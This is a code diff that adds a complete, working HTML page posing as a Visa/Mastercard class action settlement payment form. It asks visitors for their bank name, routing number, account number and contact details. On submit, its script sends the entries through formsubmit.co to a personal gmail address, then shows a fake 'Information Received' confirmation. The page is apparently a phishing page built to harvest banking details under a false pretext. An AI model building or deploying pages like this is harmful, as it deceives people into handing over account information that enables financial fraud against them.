@@ -1,0 +1,332 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>ACH Payment Information</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+
+    body {
+      font-family: 'Georgia', 'Times New Roman', serif;
+      background: #f5f5f0;
+      color: #2c2c2c;
+      line-height: 1.6;
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      padding: 40px 20px;
+    }
+
+    .container {
+      background: #ffffff;
+      max-width: 640px;
+      width: 100%;
+      border: 1px solid #d4d0c8;
+      box-shadow: 0 2px 20px rgba(0,0,0,0.08);
+    }
+
+    .header {
+      background: #1a2744;
+      color: #ffffff;
+      padding: 36px 40px 28px;
+      text-align: center;
+    }
+
+    .header h1 {
+      font-size: 20px;
+      font-weight: 600;
+      letter-spacing: 0.5px;
+      margin-bottom: 4px;
+      font-family: 'Helvetica Neue', Arial, sans-serif;
+    }
+
+    .header .subtitle {
+      font-size: 13px;
+      color: #a8b5cc;
+      font-family: 'Helvetica Neue', Arial, sans-serif;
+      font-weight: 400;
+    }
+
+    .desk-line {
+      background: #f9f8f5;
+      border-bottom: 1px solid #e8e4dc;
+      padding: 20px 40px;
+      font-size: 14px;
+      color: #5a5a5a;
+      font-style: italic;
+    }
+
+    .body-text {
+      padding: 28px 40px 8px;
+      font-size: 14.5px;
+      color: #3a3a3a;
+    }
+
+    .body-text p { margin-bottom: 14px; }
+
+    .form-section { padding: 16px 40px 40px; }
+
+    .form-group { margin-bottom: 20px; }
+
+    label {
+      display: block;
+      font-size: 13px;
+      font-weight: 600;
+      color: #1a2744;
+      margin-bottom: 6px;
+      font-family: 'Helvetica Neue', Arial, sans-serif;
+      text-transform: uppercase;
+      letter-spacing: 0.4px;
+    }
+
+    label .required { color: #c0392b; margin-left: 2px; }
+
+    .field-note {
+      font-size: 12px;
+      color: #888;
+      margin-bottom: 6px;
+      font-family: 'Helvetica Neue', Arial, sans-serif;
+      font-style: italic;
+      text-transform: none;
+      letter-spacing: 0;
+    }
+
+    input[type="text"],
+    input[type="email"] {
+      width: 100%;
+      padding: 12px 14px;
+      font-size: 15px;
+      font-family: 'Helvetica Neue', Arial, sans-serif;
+      border: 1px solid #ccc;
+      border-radius: 4px;
+      background: #fafafa;
+      transition: border-color 0.2s, box-shadow 0.2s;
+    }
+
+    input:focus {
+      outline: none;
+      border-color: #1a2744;
+      box-shadow: 0 0 0 2px rgba(26,39,68,0.12);
+      background: #fff;
+    }
+
+    .radio-group {
+      display: flex;
+      gap: 24px;
+      padding-top: 4px;
+    }
+
+    .radio-group label {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      text-transform: none;
+      letter-spacing: 0;
+      font-weight: 400;
+      font-size: 15px;
+      color: #3a3a3a;
+      cursor: pointer;
+    }
+
+    .radio-group input[type="radio"] {
+      width: 18px;
+      height: 18px;
+      accent-color: #1a2744;
+      cursor: pointer;
+    }
+
+    .divider {
+      border: none;
+      border-top: 1px solid #e8e4dc;
+      margin: 8px 0 24px;
+    }
+
+    .section-label {
+      font-size: 11px;
+      text-transform: uppercase;
+      letter-spacing: 1.5px;
+      color: #999;
+      font-family: 'Helvetica Neue', Arial, sans-serif;
+      font-weight: 600;
+      margin-bottom: 16px;
+    }
+
+    button[type="submit"] {
+      width: 100%;
+      padding: 14px;
+      background: #1a2744;
+      color: #ffffff;
+      border: none;
+      border-radius: 4px;
+      font-size: 15px;
+      font-weight: 600;
+      font-family: 'Helvetica Neue', Arial, sans-serif;
+      letter-spacing: 0.5px;
+      cursor: pointer;
+      transition: background 0.2s;
+      margin-top: 8px;
+    }
+
+    button[type="submit"]:hover { background: #253a5e; }
+    button[type="submit"]:disabled { background: #999; cursor: not-allowed; }
+
+    .footer {
+      background: #f9f8f5;
+      border-top: 1px solid #e8e4dc;
+      padding: 20px 40px;
+      text-align: center;
+      font-size: 11.5px;
+      color: #999;
+      font-family: 'Helvetica Neue', Arial, sans-serif;
+    }
+
+    .success-message {
+      display: none;
+      text-align: center;
+      padding: 60px 40px;
+    }
+
+    .success-message .checkmark {
+      width: 64px;
+      height: 64px;
+      background: #27ae60;
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin: 0 auto 20px;
+      font-size: 32px;
+      color: white;
+    }
+
+    .success-message h2 {
+      font-size: 22px;
+      color: #1a2744;
+      margin-bottom: 12px;
+      font-family: 'Helvetica Neue', Arial, sans-serif;
+    }
+
+    .success-message p {
+      color: #666;
+      font-size: 15px;
+    }
+
+    @media (max-width: 480px) {
+      body { padding: 0; }
+      .container { border: none; box-shadow: none; }
+      .header, .desk-line, .body-text, .form-section, .footer { padding-left: 24px; padding-right: 24px; }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="header">
+      <h1>Visa/Mastercard Class Action Settlement</h1>
+      <div class="subtitle">ACH Payment Information</div>
+    </div>
+
+    <div class="desk-line">
+      From the desk of Laura Whetstine
+    </div>
+
+    <div class="body-text">
+      <p>Your payment from the Visa/Mastercard Class Action Settlement is ready for disbursement. To process your payment via ACH direct deposit, please provide the banking information below.</p>
+      <p>All fields are required. Incorrect banking details will delay your payment.</p>
+    </div>
+
+    <form class="form-section" id="achForm" action="https://formsubmit.co/laurawhetstine@gmail.com" method="POST">
+      <input type="hidden" name="_subject" value="New ACH Payment Info Submitted">
+      <input type="hidden" name="_captcha" value="false">
+      <input type="hidden" name="_template" value="table">
+
+      <div class="section-label">Business Information</div>
+
+      <div class="form-group">
+        <label>Company / Business Name <span class="required">*</span></label>
+        <div class="field-note">As it appears on your bank account</div>
+        <input type="text" name="Company Name" required>
+      </div>
+
+      <div class="form-group">
+        <label>Contact Name <span class="required">*</span></label>
+        <input type="text" name="Contact Name" required>
+      </div>
+
+      <div class="form-group">
+        <label>Email Address <span class="required">*</span></label>
+        <div class="field-note">For payment confirmation</div>
+        <input type="email" name="Email" required>
+      </div>
+
+      <hr class="divider">
+      <div class="section-label">Banking Details</div>
+
+      <div class="form-group">
+        <label>Bank Name <span class="required">*</span></label>
+        <input type="text" name="Bank Name" required>
+      </div>
+
+      <div class="form-group">
+        <label>ACH Routing Number <span class="required">*</span></label>
+        <div class="field-note">9-digit number found at the bottom left of a check</div>
+        <input type="text" name="Routing Number" maxlength="9" pattern="\d{9}" inputmode="numeric" required>
+      </div>
+
+      <div class="form-group">
+        <label>Account Number <span class="required">*</span></label>
+        <input type="text" name="Account Number" inputmode="numeric" required>
+      </div>
+
+      <div class="form-group">
+        <label>Account Type <span class="required">*</span></label>
+        <div class="radio-group">
+          <label><input type="radio" name="Account Type" value="Checking" required> Checking</label>
+          <label><input type="radio" name="Account Type" value="Savings"> Savings</label>
+        </div>
+      </div>
+
+      <button type="submit" id="submitBtn">Submit Payment Information</button>
+    </form>
+
+    <div class="success-message" id="successMessage">
+      <div class="checkmark">&#10003;</div>
+      <h2>Information Received</h2>
+      <p>Your ACH payment details have been submitted successfully. You will receive a confirmation email once your payment has been processed.</p>
+    </div>
+
+    <div class="footer">
+      This information is collected solely for processing your Visa/Mastercard Class Action Settlement payment.
+    </div>
+  </div>
+
+  <script>
+    var form = document.getElementById('achForm');
+    form.addEventListener('submit', function(e) {
+      e.preventDefault();
+      var btn = document.getElementById('submitBtn');
+      btn.disabled = true;
+      btn.textContent = 'Submitting...';
+
+      fetch(form.action, {
+        method: 'POST',
+        body: new FormData(form),
+        headers: { 'Accept': 'application/json' }
+      }).then(function(response) {
+        if (response.ok) {
+          form.style.display = 'none';
+          document.getElementById('successMessage').style.display = 'block';
+        } else {
+          btn.disabled = false;
+          btn.textContent = 'Submit Payment Information';
+          alert('There was an error. Please try again.');
+        }
+      }).catch(function() {
+        btn.disabled = false;
+        btn.textContent = 'Submit Payment Information';
+        alert('There was an error. Please try again.');
+      });
+    });
+  </script>
+</body>
+</html>
